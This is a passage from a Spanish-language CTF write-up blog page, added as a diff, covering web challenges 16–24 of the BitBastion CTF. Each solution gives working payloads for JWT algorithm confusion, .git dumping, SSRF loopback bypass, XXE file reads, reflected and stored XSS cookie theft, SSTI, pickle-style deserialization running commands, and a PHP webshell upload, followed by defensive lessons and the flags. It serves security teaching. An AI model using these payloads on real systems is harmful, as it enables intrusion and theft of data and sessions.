+<span class="n">sig</span> <span class="o">=</span> <span class="nf">b64u</span><span class="p">(</span><span class="n">hmac</span><span class="p">.</span><span class="nf">new</span><span class="p">(</span><span class="n">pem</span><span class="p">,</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">hdr</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">pay</span><span class="si">}</span><span class="sh">"</span><span class="p">.</span><span class="nf">encode</span><span class="p">(),</span> <span class="n">hashlib</span><span class="p">.</span><span class="n">sha256</span><span class="p">).</span><span class="nf">digest</span><span class="p">())</span>
+<span class="n">token</span> <span class="o">=</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">hdr</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">pay</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">sig</span><span class="si">}</span><span class="sh">"</span>
+
+<span class="n">req</span> <span class="o">=</span> <span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">.</span><span class="nc">Request</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="sh">"</span><span class="s">/panel</span><span class="sh">"</span><span class="p">,</span> <span class="n">headers</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">Authorization</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">Bearer </span><span class="sh">"</span> <span class="o">+</span> <span class="n">token</span><span class="p">})</span>
+<span class="nf">print</span><span class="p">(</span><span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">.</span><span class="nf">urlopen</span><span class="p">(</span><span class="n">req</span><span class="p">).</span><span class="nf">read</span><span class="p">().</span><span class="nf">decode</span><span class="p">())</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-15">Flag</h3>
+
+<pre><code class="language-text">BitBastion{rs256_a_hs256_c0n_l4_cl4v3_publ1c4}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lección: el servidor debe <strong>fijar</strong> el algoritmo esperado (<code>algorithms=["RS256"]</code>), no dejar
+que lo elija el token. Mezclar un verificador que acepta RS256 y HS256 con la misma clave es
+la vulnerabilidad clásica de las librerías JWT mal usadas.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-17--despliegue-descuidado-100-pts">17 — Despliegue descuidado (100 pts)</h2>
+
+<blockquote>
+  <p><em>El sitio del club se subió «a lo rápido» y quedó algo de más en el servidor. La página no
+muestra nada interesante, pero el historial del proyecto cuenta otra historia.</em></p>
+</blockquote>
+
+<p><strong>Directorio <code>.git/</code> expuesto.</strong> Al desplegar copiando la carpeta del proyecto quedó servible
+<code>/.git/</code>. Con eso se reconstruye todo el repositorio —y su historial— aunque la web no enlace a
+nada. Lo rápido es <code>git-dumper "$URL/.git/" repo</code>; a mano, se recorre la cadena de
+objetos <code>HEAD → rama → commit → árbol → blobs</code>:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">re</span><span class="p">,</span> <span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">,</span> <span class="n">zlib</span>
+
+<span class="n">base</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8017/git/.git/</span><span class="sh">"</span>   <span class="c1"># &lt;-- cambia esto por la URL de tu despliegue
+</span><span class="k">def</span> <span class="nf">leer</span><span class="p">(</span><span class="n">ruta</span><span class="p">):</span>
+    <span class="k">return</span> <span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">.</span><span class="nf">urlopen</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="n">ruta</span><span class="p">).</span><span class="nf">read</span><span class="p">()</span>
+
+<span class="k">def</span> <span class="nf">objeto</span><span class="p">(</span><span class="n">sha</span><span class="p">):</span>
+    <span class="n">crudo</span> <span class="o">=</span> <span class="n">zlib</span><span class="p">.</span><span class="nf">decompress</span><span class="p">(</span><span class="nf">leer</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">objects/</span><span class="si">{</span><span class="n">sha</span><span class="p">[</span><span class="si">:</span><span class="mi">2</span><span class="p">]</span><span class="si">}</span><span class="s">/</span><span class="si">{</span><span class="n">sha</span><span class="p">[</span><span class="mi">2</span><span class="si">:</span><span class="p">]</span><span class="si">}</span><span class="sh">"</span><span class="p">))</span>
+    <span class="n">_</span><span class="p">,</span> <span class="n">_</span><span class="p">,</span> <span class="n">cuerpo</span> <span class="o">=</span> <span class="n">crudo</span><span class="p">.</span><span class="nf">partition</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="se">\x00</span><span class="sh">"</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">cuerpo</span>
+
+<span class="n">ref</span> <span class="o">=</span> <span class="nf">leer</span><span class="p">(</span><span class="sh">"</span><span class="s">HEAD</span><span class="sh">"</span><span class="p">).</span><span class="nf">decode</span><span class="p">().</span><span class="nf">split</span><span class="p">(</span><span class="sh">"</span><span class="s">: </span><span class="sh">"</span><span class="p">,</span> <span class="mi">1</span><span class="p">)[</span><span class="mi">1</span><span class="p">].</span><span class="nf">strip</span><span class="p">()</span>
+<span class="n">commit</span> <span class="o">=</span> <span class="nf">objeto</span><span class="p">(</span><span class="nf">leer</span><span class="p">(</span><span class="n">ref</span><span class="p">).</span><span class="nf">decode</span><span class="p">().</span><span class="nf">strip</span><span class="p">())</span>
+<span class="n">tree</span> <span class="o">=</span> <span class="nf">objeto</span><span class="p">(</span><span class="n">re</span><span class="p">.</span><span class="nf">search</span><span class="p">(</span><span class="sa">rb</span><span class="sh">"</span><span class="s">tree ([0-9a-f]{40})</span><span class="sh">"</span><span class="p">,</span> <span class="n">commit</span><span class="p">).</span><span class="nf">group</span><span class="p">(</span><span class="mi">1</span><span class="p">).</span><span class="nf">decode</span><span class="p">())</span>
+<span class="n">i</span> <span class="o">=</span> <span class="mi">0</span>
+<span class="k">while</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="nf">len</span><span class="p">(</span><span class="n">tree</span><span class="p">):</span>                              <span class="c1"># "&lt;modo&gt; &lt;nombre&gt;\x00&lt;20 bytes sha&gt;"
+</span>    <span class="n">j</span> <span class="o">=</span> <span class="n">tree</span><span class="p">.</span><span class="nf">index</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="se">\x00</span><span class="sh">"</span><span class="p">,</span> <span class="n">i</span><span class="p">)</span>
+    <span class="n">sha</span> <span class="o">=</span> <span class="n">tree</span><span class="p">[</span><span class="n">j</span> <span class="o">+</span> <span class="mi">1</span><span class="p">:</span><span class="n">j</span> <span class="o">+</span> <span class="mi">21</span><span class="p">].</span><span class="nf">hex</span><span class="p">()</span>
+    <span class="n">i</span> <span class="o">=</span> <span class="n">j</span> <span class="o">+</span> <span class="mi">21</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="p">.</span><span class="nf">search</span><span class="p">(</span><span class="sa">rb</span><span class="sh">"</span><span class="s">BitBastion\{[^}]+\}</span><span class="sh">"</span><span class="p">,</span> <span class="nf">objeto</span><span class="p">(</span><span class="n">sha</span><span class="p">))</span>
+    <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+        <span class="nf">print</span><span class="p">(</span><span class="n">m</span><span class="p">.</span><span class="nf">group</span><span class="p">().</span><span class="nf">decode</span><span class="p">())</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-16">Flag</h3>
+
+<pre><code class="language-text">BitBastion{f1ltr4st3_3l_d1r3ct0r10_p0r_g1t}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lección: nunca despliegues la carpeta <code>.git/</code> (ni <code>.env</code>, ni <code>.svn/</code>). El servidor debe
+bloquear esas rutas, y el despliegue debería exportar solo los archivos construidos, no el
+repositorio entero.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-18--vista-previa-100-pts">18 — Vista previa (100 pts)</h2>
+
+<blockquote>
+  <p><em>El club tiene un previsualizador de enlaces: le das una URL y el servidor la visita para
+mostrarte una vista previa. Bloquea las direcciones internas… ¿o solo algunas formas de
+escribirlas? Hay un panel interno escuchando en el propio servidor.</em></p>
+</blockquote>
+
+<p><strong>SSRF con bypass del filtro de loopback.</strong> El filtro bloquea los literales <code>localhost</code> y
+<code>127.0.0.1</code>, pero la IP de loopback admite muchas representaciones: decimal <code>2130706433</code>, hex
+<code>0x7f000001</code>, forma corta <code>127.1</code> o IPv6 <code>::1</code>. Ninguna coincide con el literal prohibido, y
+todas apuntan al mismo sitio. Alcanzamos el panel interno:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/fetch?url=http://2130706433/"</span>   <span class="c"># 2130706433 == 127.0.0.1</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-17">Flag</h3>
+
+<pre><code class="language-text">BitBastion{ssrf_byp4ss_c0n_1p_d3c1m4l_0_h3x}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lección: las listas negras de SSRF se esquivan siempre. Hay que resolver el host a IP y
+<strong>rechazar</strong> rangos privados/loopback (<code>127.0.0.0/8</code>, <code>10/8</code>, <code>169.254/16</code>, <code>::1</code>), validar
+tras la resolución DNS y, si se puede, salir por un proxy sin acceso a la red interna.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-19--ficha-de-socio-150-pts">19 — Ficha de socio (150 pts)</h2>
+
+<blockquote>
+  <p><em>El club importa fichas de socios en formato XML. El procesador es «completo»: admite
+definiciones de tipo (DOCTYPE) y entidades. Quizá puedas hacer que lea algo que no debería.</em></p>
+</blockquote>
+
+<p><strong>XXE (XML External Entity).</strong> El parser procesa <code>DOCTYPE</code> y entidades externas. Declaramos una
+entidad que apunta a un archivo del servidor con <code>file://</code> y la referenciamos dentro de un
+campo que luego se refleja en la respuesta:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/import"</span> <span class="nt">-H</span> <span class="s2">"Content-Type: application/xml"</span> <span class="nt">--data-binary</span> @- <span class="o">&lt;&lt;</span><span class="sh">'</span><span class="no">XML</span><span class="sh">'
+&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE socio [ &lt;!ENTITY xxe SYSTEM "file:///etc/club/flag.txt"&gt; ]&gt;
+&lt;socio&gt;&lt;nombre&gt;&amp;xxe;&lt;/nombre&gt;&lt;rol&gt;recluta&lt;/rol&gt;&lt;/socio&gt;
+</span><span class="no">XML
+</span></code></pre></div></div>
+
+<p>El contenido de <code>/etc/club/flag.txt</code> sale donde el servidor esperaba el <code>&lt;nombre&gt;</code>.</p>
+
+<h3 id="s-flag-18">Flag</h3>
+
+<pre><code class="language-text">BitBastion{xxe_l33_4rch1v0s_c0n_3nt1d4d3s_3xt3rn4s}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lección: deshabilita el procesamiento de DTD y entidades externas en el parser
+(<code>resolve_entities=False</code>, <code>no_network</code>, <code>defusedxml</code>). XXE permite leer archivos, SSRF e
+incluso DoS (<em>billion laughs</em>).</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-20--buscador-curioso-100-pts">20 — Buscador curioso (100 pts)</h2>
+
+<blockquote>
+  <p><em>El buscador del club te muestra lo que escribiste… tal cual. Hay un administrador que abre
+los enlaces que le reportas, y su sesión vale oro. Un filtro intenta frenar los scripts, pero
+no mira más que una cosa.</em></p>
+</blockquote>
+
+<p><strong>XSS reflejado con bypass de filtro.</strong> El parámetro <code>?q</code> se refleja sin escapar. El filtro
+solo borra la cadena <code>&lt;script&gt;</code> <strong>en minúsculas</strong>: no cubre otras etiquetas ni los manejadores
+de evento. Un <code>&lt;img onerror=…&gt;</code> ejecuta igual. Luego se reporta el enlace al admin, que lo abre
+con su sesión:</p>
+
+<pre><code class="language-text">payload:  &lt;img src=x onerror=alert(document.cookie)&gt;
+</code></pre>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># el admin visita la URL que le reportamos y su cookie se filtra</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/reportar?url=</span><span class="nv">$URL</span><span class="s2">/%3Fq%3D%3Cimg%20src%3Dx%20onerror%3Dalert(document.cookie)%3E"</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-19">Flag</h3>
+
+<pre><code class="language-text">BitBastion{xss_r3fl3j4d0_byp4ss_d3l_f1ltr0}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lección: las listas negras de XSS («borra <code>&lt;script&gt;</code>») nunca son completas. La defensa es
+<strong>escapar según el contexto</strong> de salida (HTML, atributo, JS) y una <code>Content-Security-Policy</code>
+que impida ejecutar scripts en línea.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-21--libro-de-visitas-100-pts">21 — Libro de visitas (100 pts)</h2>
+
+<blockquote>
+  <p><em>Deja un mensaje en el muro del club. El administrador revisa el muro de vez en cuando con su
+sesión abierta… y los comentarios se muestran tal cual se escriben.</em></p>
+</blockquote>
+
+<p><strong>XSS almacenado.</strong> Los comentarios se guardan y se renderizan <strong>sin escapar</strong>, así que el
+vector queda plantado en la página para todo el que la visite. Publicamos el comentario
+malicioso y, cuando el admin revisa el muro, su cookie se filtra:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="nt">--data-urlencode</span> <span class="s1">'comentario=&lt;img src=x onerror=alert(document.cookie)&gt;'</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/revisar"</span>    <span class="c"># simula al admin abriendo el muro</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-20">Flag</h3>
+
+<pre><code class="language-text">BitBastion{xss_4lm4c3n4d0_r0b4_l4_c00k13_d3l_4dm1n}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lección: el XSS almacenado es peor que el reflejado porque no necesita engañar a la víctima
+con un enlace: basta que visite una página normal. Escapa siempre al renderizar contenido de
+usuario y marca las cookies de sesión como <code>HttpOnly</code>.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-22--tarjeta-de-bienvenida-150-pts">22 — Tarjeta de bienvenida (150 pts)</h2>
+
+<blockquote>
+  <p><em>El club te genera una tarjeta de bienvenida personalizada con tu nombre. El generador es más
+listo de lo que parece: evalúa pequeñas expresiones. A ver qué más sabe hacer.</em></p>
+</blockquote>
+
+<p><strong>SSTI (Server-Side Template Injection).</strong> El <code>nombre</code> se incrusta <strong>dentro</strong> de la plantilla y
+luego se evalúan las expresiones <code>{{ … }}</code>. Se confirma con <code>{{ 7*7 }}</code> → <code>49</code> (si saliera el
+texto tal cual en lugar de <code>49</code>, no habría SSTI; aquí se evalúa). El contexto expone un objeto <code>config</code>, y la flag está
+en <code>config.FLAG</code>:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/?nombre=%7B%7B%207*7%20%7D%7D"</span>        <span class="c"># comprobación: 49</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/?nombre=%7B%7B%20config.FLAG%20%7D%7D"</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-21">Flag</h3>
+
+<pre><code class="language-text">BitBastion{sst1_3n_l4_pl4nt1ll4_d3_b13nv3n1d4}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lección: nunca metas entrada del usuario en el <strong>código fuente</strong> de la plantilla. Pásala como
+<strong>dato</strong> a un <code>render</code> con contexto acotado; en motores reales (Jinja2) el SSTI escala a RCE a
+través de los atributos internos de los objetos.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-23--preferencias-150-pts">23 — Preferencias (150 pts)</h2>
+
+<blockquote>
+  <p><em>El portal recuerda tus preferencias (tema, color) en una cookie. Para «recordarlas», el
+servidor deserializa esa cookie al estilo de pickle… confiando en lo que venga dentro.</em></p>
+</blockquote>
+
+<p><strong>Deserialización insegura.</strong> La cookie <code>prefs</code> es <code>base64(JSON)</code>, y al deserializar el
+servidor respeta una directiva <code>__reduce__</code>: si el objeto la trae, «reconstruye» llamando a la
+función indicada con sus argumentos — el mismo mecanismo que hace peligroso a <code>pickle</code>.
+Forjamos una cookie que ejecute un comando:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">base64</span>
+<span class="kn">import</span> <span class="n">json</span>
+<span class="kn">import</span> <span class="n">urllib.request</span>
+
+<span class="n">url</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8023/serial</span><span class="sh">"</span>   <span class="c1"># &lt;-- cambia esto por la URL de tu despliegue
+</span>
+<span class="c1"># La directiva __reduce__ pide llamar a os.system con el comando como argumento.
+</span><span class="n">prefs</span> <span class="o">=</span> <span class="p">{</span><span class="sh">"</span><span class="s">__reduce__</span><span class="sh">"</span><span class="p">:</span> <span class="p">[</span><span class="sh">"</span><span class="s">os.system</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">cat /flag.txt</span><span class="sh">"</span><span class="p">]}</span>
+<span class="n">cookie</span> <span class="o">=</span> <span class="n">base64</span><span class="p">.</span><span class="nf">urlsafe_b64encode</span><span class="p">(</span><span class="n">json</span><span class="p">.</span><span class="nf">dumps</span><span class="p">(</span><span class="n">prefs</span><span class="p">).</span><span class="nf">encode</span><span class="p">()).</span><span class="nf">decode</span><span class="p">().</span><span class="nf">rstrip</span><span class="p">(</span><span class="sh">"</span><span class="s">=</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="n">peticion</span> <span class="o">=</span> <span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">.</span><span class="nc">Request</span><span class="p">(</span><span class="n">url</span> <span class="o">+</span> <span class="sh">"</span><span class="s">/</span><span class="sh">"</span><span class="p">,</span> <span class="n">headers</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">Cookie</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">prefs=</span><span class="sh">"</span> <span class="o">+</span> <span class="n">cookie</span><span class="p">})</span>
+<span class="nf">print</span><span class="p">(</span><span class="n">urllib</span><span class="p">.</span><span class="n">request</span><span class="p">.</span><span class="nf">urlopen</span><span class="p">(</span><span class="n">peticion</span><span class="p">).</span><span class="nf">read</span><span class="p">().</span><span class="nf">decode</span><span class="p">())</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-22">Flag</h3>
+
+<pre><code class="language-text">BitBastion{d3s3r14l1z4c10n_1ns3gur4_c0n_r3duc3}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lección: no deserialices datos controlados por el usuario con formatos que ejecutan código
+(<code>pickle</code>, o este <code>__reduce__</code> imitado). Usa JSON «plano» hacia estructuras conocidas y firma
+las cookies (HMAC) para que no se puedan alterar.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-24--foto-de-perfil-100-pts">24 — Foto de perfil (100 pts)</h2>
+
+<blockquote>
+  <p><em>Sube tu foto de perfil al club. Solo se aceptan imágenes, claro… pero el guardia de la puerta
+solo mira el final del nombre del archivo.</em></p>
+</blockquote>
+
+<p><strong>Subida con doble extensión.</strong> La validación solo comprueba que el nombre <strong>termine</strong> en una
+extensión de imagen. Un <code>shell.php.png</code> pasa el filtro (acaba en <code>.png</code>) pero el servidor lo
+sirve/ejecuta como PHP por contener <code>.php</code>. Subimos una webshell y la invocamos:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># shell.php.png  -&gt;  &lt;?php system($_GET["c"]); ?&gt;</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="nt">-F</span> <span class="s1">'archivo=@shell.php.png;type=image/png'</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/archivos/shell.php.png?c=cat%20/flag.txt"</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-23">Flag</h3>
+
+<pre><code class="language-text">BitBastion{sub1d4_c0n_d0bl3_3xt3ns10n_php}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p>Lección: valida el <strong>tipo real</strong> del archivo (magic bytes), no la extensión; renombra con un
+nombre generado y una extensión segura; y guarda las subidas en un directorio <strong>sin permiso
+de ejecución</strong>, servido como contenido estático inerte.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-cierre-de-la-categoría-y-de-la-serie">Cierre de la categoría (y de la serie)</h2>
+
+<p>La categoría Web resume casi todo el OWASP Top 10 en miniatura:</p>
+
+<ul>
+  <li><strong>Inspector / Robots</strong> — no existe el “secreto” en el cliente.</li>
+  <li><strong>Galletas / Pase digital</strong> — estado de sesión sin firmar o con <code>alg:none</code>.</li>
+  <li><strong>Login</strong> — SQL injection.</li>
+  <li><strong>BitNotas</strong> — IDOR (autorización por objeto).</li>
+  <li><strong>Solo socios</strong> — confiar en cabeceras que pone el cliente.</li>
+  <li><strong>BitTienda</strong> — validar solo en el navegador.</li>
+  <li><strong>Documentos</strong> — path traversal y filtros ingenuos.</li>
+  <li><strong>Diagnóstico de red</strong> — inyección de comandos.</li>
+  <li><strong>Salida segura</strong> — open redirect por mirar una subcadena en vez del host.</li>
+  <li><strong>Tu perfil</strong> — asignación masiva: campos que el formulario no mostraba.</li>
+  <li><strong>Acceso del club</strong> — inyección NoSQL con operadores (<code>$ne</code>).</li>
+  <li><strong>¿Eres socio?</strong> — SQLi a ciegas: un bit de información por pregunta.</li>
+  <li><strong>El pase VIP</strong> — confusión de algoritmo JWT (RS256 → HS256).</li>
+  <li><strong>Despliegue descuidado</strong> — <code>.git/</code> servido: el repositorio entero, al aire.</li>
+  <li><strong>Vista previa</strong> — SSRF esquivando un filtro de loopback por notación.</li>
+  <li><strong>Ficha de socio</strong> — XXE: entidades externas que leen archivos del servidor.</li>
+  <li><strong>Buscador curioso / Libro de visitas</strong> — XSS reflejado y almacenado.</li>
+  <li><strong>Tarjeta de bienvenida</strong> — SSTI en un motor de plantillas.</li>
+  <li><strong>Preferencias</strong> — deserialización insegura (<code>__reduce__</code>).</li>
+  <li><strong>Foto de perfil</strong> — subida con doble extensión.</li>
+  <li><strong>La Fortaleza</strong> — cómo se ve un ataque <strong>real</strong>: no una bala de plata, sino una cadena de
+fallos pequeños donde la salida de cada uno es la entrada del siguiente.</li>
+</ul>
+
+<p>El mensaje de fondo de todo el CTF: la seguridad se rompe por la <strong>suma</strong> de descuidos. Un
+filtro que casi funciona, un hash un poco débil, una comprobación que falta. Cada muralla de
+La Fortaleza era, por separado, un error “menor”. Juntas, son 300 puntos.</p>
+
+<p>Con esto cierro los writeups del <strong>CTF de BitBastion</strong> (los de las otras categorías están en
+<a href="#/blog">la categoría BitBastion</a>).
+Gracias a todos los que jugaron. 🏰</p>
+</div></div></main></div>
+<footer>
+  <p class="frase"><span>hack</span>, <span>learn</span>, <span>write it down</span>, <span>repeat</span></p>
+  <p class="pie"><a href="#/blog" data-i="nav.blog">Writeups</a><a href="#/proyectos" data-i="nav.proyectos">Proyectos</a><a href="#/about" data-i="nav.about">About</a><button type="button" data-abre="juego" data-i="j.titulo">Caza de bugs</button><button type="button" data-abre="atajos" data-i="atajos">Atajos</button><a href="https://github.com/b4rp">GitHub</a><a href="feed.xml">RSS</a></p>
+  <p>© b4rp</p>
+</footer>
+<button id="subir" type="button" data-ia="subir" aria-label="Subir" hidden><i data-icono="subir"></i></button>
+<canvas id="transicion" aria-hidden="true"></canvas>
+<canvas id="capa" aria-hidden="true" hidden></canvas>
+
+<script src="datos.js?v=90"></script>
+<script src="contenido/web.js"></script>
+<script src="iconos.js?v=90"></script>
+<script src="idioma.js?v=90"></script>
+<script src="letras.js?v=90"></script>
+<script src="arana.js?v=90"></script>
+<script src="tema.js?v=90"></script>
+<script src="zeus-dibujo.js?v=90"></script>
+<script src="trazos.js?v=90"></script>
+<script src="formas.js?v=90"></script>
+<script src="figuras.js?v=90"></script>
+<script src="hilo.js?v=90"></script>
+<script src="paginas.js?v=90"></script>
+<script src="extras.js?v=90"></script>
+<script src="lectura.js?v=90"></script>
+<script src="taller.js?v=90"></script>
+<script src="juego.js?v=90"></script>
+<script src="app.js?v=90"></script>
+<script src="mano.js?v=90"></script>
+<script src="mascota.js?v=90"></script>
+<script src="fondo.js?v=90"></script>
+
+</body>
 </html>
